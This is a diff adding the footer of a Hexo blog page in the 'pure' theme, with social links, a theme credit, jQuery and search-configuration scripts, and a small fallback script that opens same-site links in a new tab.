+        <li><a href="https://www.behance.net/cofess" target="_blank" title="Behance" data-toggle=tooltip data-placement=top><i class="icon icon-behance"></i></a></li>
+        
+        <li><a href="/atom.xml" target="_blank" title="Rss" data-toggle=tooltip data-placement=top><i class="icon icon-rss"></i></a></li>
+        
+    </ul>
+
+    <div class="copyright">
+    	
+        <div class="publishby">
+        	Theme by <a href="https://github.com/cofess" target="_blank"> cofess </a>base on <a href="https://github.com/cofess/hexo-theme-pure" target="_blank">pure</a>.
+        </div>
+    </div>
+</footer>
+  <script src="//cdn.jsdelivr.net/npm/jquery@1.12.4/dist/jquery.min.js"></script>
+<script>
+window.jQuery || document.write('<script src="js/jquery.min.js"><\/script>')
+</script>
+
+<script src="/js/plugin.min.js"></script>
+
+
+<script src="/js/application.js"></script>
+
+
+    <script>
+(function (window) {
+    var INSIGHT_CONFIG = {
+        TRANSLATION: {
+            POSTS: '文章',
+            PAGES: '页面',
+            CATEGORIES: '分类',
+            TAGS: '标签',
+            UNTITLED: '(未命名)',
+        },
+        ROOT_URL: '/',
+        CONTENT_URL: '/content.json',
+    };
+    window.INSIGHT_CONFIG = INSIGHT_CONFIG;
+})(window);
+</script>
+
+<script src="/js/insight.js"></script>
+
+
+
+
+
+
+   
+
+
+
+
+
+
+
+
+
+<script>
+(function () {
+  // Native target="_blank" opens a real new tab; keep it as the primary path.
+  if ("target" in document.createElement("a")) {
+    return;
+  }
+  function isSourceHost(host) {
+    return host === "www.pingquan.vip" || host === "pingquan.vip";
+  }
+  document.addEventListener("click", function (event) {
+    if (event.defaultPrevented || event.button !== 0 ||
+        event.metaKey || event.ctrlKey || event.shiftKey || event.altKey) {
+      return;
+    }
+    var link = event.target;
+    while (link && link.tagName !== "A") {
+      link = link.parentNode;
+    }
+    if (!link || !link.href || !isSourceHost(link.hostname)) {
+      return;
+    }
+    if (link.target !== "_blank") {
+      return;
+    }
+    var win = window.open(link.href, "_blank");
+    if (win) {
+      try { win.opener = null; } catch (e) {}
+      event.preventDefault();
+    } else {
+      // New tab blocked: fall back to the current tab.
+      event.preventDefault();
+      window.location.href = link.href;
+    }
+  }, false);
+})();
+</script>
+</body>
+</html>
